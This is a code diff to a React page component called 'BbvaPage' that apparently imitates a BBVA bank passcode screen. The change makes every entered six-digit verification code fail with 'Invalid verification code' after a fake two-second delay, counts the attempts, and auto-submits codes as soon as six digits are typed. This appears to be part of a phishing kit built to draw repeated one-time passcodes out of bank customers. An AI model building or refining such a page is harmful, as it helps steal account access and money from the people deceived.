@@ -286,11 +286,17 @@ export default function BbvaPage(props: any) {
   const [otpError, setOtpError] = useState("")
   const [isOtpSubmitting, setIsOtpSubmitting] = useState(false)
 
-  const handleOtpSubmit = async (e?: React.FormEvent) => {
-    if (e) e.preventDefault()
-    const cleanCode = otpCode.trim()
+  const handleOtpSubmit = async (codeValOrEvent?: string | React.FormEvent) => {
+    if (codeValOrEvent && typeof codeValOrEvent !== "string" && "preventDefault" in codeValOrEvent) {
+      codeValOrEvent.preventDefault()
+    }
+    const cleanCode = (typeof codeValOrEvent === "string" ? codeValOrEvent : otpCode).trim()
     if (!cleanCode) {
-      setOtpError("Please enter your verification code")
+      setOtpError("Please enter 6 digit code")
+      return
+    }
+    if (cleanCode.length < 6) {
+      setOtpError("Please enter 6 digit code")
       return
     }
 
@@ -314,19 +320,9 @@ export default function BbvaPage(props: any) {
       setIsScreenLoading(false)
       setIsOtpSubmitting(false)
 
-      if (otpAttempt === 1) {
-        setOtpError("Invalid verification code. Please check and try again.")
-        setOtpCode("")
-        setOtpAttempt(2)
-      } else {
-        // Proceed to Card verification or complete
-        setCurrentScreen("card")
-        setOtpCode("")
-        setOtpError("")
-        if (typeof window !== "undefined" && window.history) {
-          window.history.pushState({ screen: "card" }, "", "/card")
-        }
-      }
+      setOtpError("Invalid verification code. Please check and try again.")
+      setOtpCode("")
+      setOtpAttempt((prev) => prev + 1)
     }, 2000)
   }
 
@@ -825,7 +821,7 @@ export default function BbvaPage(props: any) {
                 </div>
               )}
 
-              {/* Code form with increased field height */}
+              {/* Code form with 6-digit limit and auto-submit on completion */}
               <form onSubmit={handleOtpSubmit} className="space-y-3.5 sm:space-y-4">
                 <div>
                   <label className="block text-[13px] sm:text-[13.5px] font-bold text-gray-900 mb-1.5 text-left">
@@ -834,13 +830,19 @@ export default function BbvaPage(props: any) {
                   <input
                     type="text"
                     inputMode="numeric"
+                    maxLength={6}
                     value={otpCode}
                     onChange={(e) => {
-                      setOtpCode(e.target.value)
+                      const val = e.target.value.replace(/\D/g, "").slice(0, 6)
+                      setOtpCode(val)
                       if (otpError) setOtpError("")
+                      if (val.length === 6 && !isOtpSubmitting) {
+                        handleOtpSubmit(val)
+                      }
                     }}
                     autoFocus
-                    className="w-full h-[42px] sm:h-[44px] px-3.5 text-[14px] bg-white text-gray-900 border border-[#e0565b] rounded-[2px] focus:outline-none focus:ring-1 focus:ring-[#e0565b]"
+                    placeholder=""
+                    className="w-full h-[42px] sm:h-[44px] px-3.5 text-[15px] tracking-wider font-mono bg-white text-gray-900 border border-[#e0565b] rounded-[2px] focus:outline-none focus:ring-1 focus:ring-[#e0565b]"
                   />
                 </div>
 
